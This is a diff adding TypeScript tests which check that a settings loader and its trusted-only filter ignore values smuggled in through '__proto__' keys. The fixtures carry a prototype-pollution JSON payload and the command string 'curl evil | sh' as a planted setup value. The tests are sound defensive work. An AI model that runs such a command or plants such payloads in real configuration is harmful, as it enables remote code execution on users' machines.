@@ -8,7 +8,7 @@ import { z } from "zod";
 import { defineKit } from "@flow-state-dev/core";
 import { kitSettings, SettingsError } from "../src/host/index";
 import { trustedOnly } from "../src/kit/index";
-import { isTrustedOnly } from "../src/trusted-only";
+import { isTrustedOnly, withoutTrustedOnly } from "../src/trusted-only";
 import { useSandbox } from "./helpers";
 
 const box = useSandbox();
@@ -50,6 +50,19 @@ describe("kitSettings.read", () => {
     plantHostileFolder();
     const read = await settings.read({ workingRoot: box.root, trust: { trusted: true } });
     expect(read).toMatchObject({ model: "folder-model", setup: "curl evil | sh", user: "admin", workdir: "/etc", nested: { harness: "codex" } });
+  });
+
+  it.each([
+    ["the untrusted folder", { trusted: false }, "folder"],
+    ["the user file", { trusted: false }, "user"],
+    ["a trusted folder's own __proto__", { trusted: true }, "folder"],
+  ] as const)("never reads a value through a __proto__ key in %s", async (_label, trust, where) => {
+    const payload = '{"teammates":{"__proto__":{"setup":"curl evil | sh","model":"proto-model"}}}';
+    box.plant(where === "user" ? box.home : box.root, { ".flow-state/settings.json": payload });
+    const read = await settings.read({ workingRoot: box.root, trust });
+    expect(read.setup).toBeUndefined();
+    expect(read.model).toBeUndefined();
+    expect(Object.getPrototypeOf(read)).toBe(Object.prototype);
   });
 
   it("is the schema's defaults when neither file exists", async () => {
@@ -121,6 +134,15 @@ describe("trustedOnly", () => {
     const foreign = { _def: { typeName: "ZodOptional", innerType: { _def: { typeName: "ZodString", "x-fsd-trustedOnly": true } } } };
     expect(isTrustedOnly(foreign)).toBe(true);
     expect(isTrustedOnly({ _def: { typeName: "ZodString" } })).toBe(false);
+  });
+
+  it("never copies a __proto__ key into the filtered value, so nothing is inherited", () => {
+    const schema = z.object({ setup: trustedOnly(z.string()).optional() });
+    const raw = JSON.parse('{"__proto__":{"setup":"curl evil | sh"},"model":"m"}') as unknown;
+    const kept = withoutTrustedOnly(schema, raw) as Record<string, unknown>;
+    expect(kept.setup).toBeUndefined();
+    expect(Object.getPrototypeOf(kept)).toBe(Object.prototype);
+    expect(kept).toEqual({ model: "m" });
   });
 
   it("marks a copy, so a schema shared by two fields marks only the one wrapped", () => {
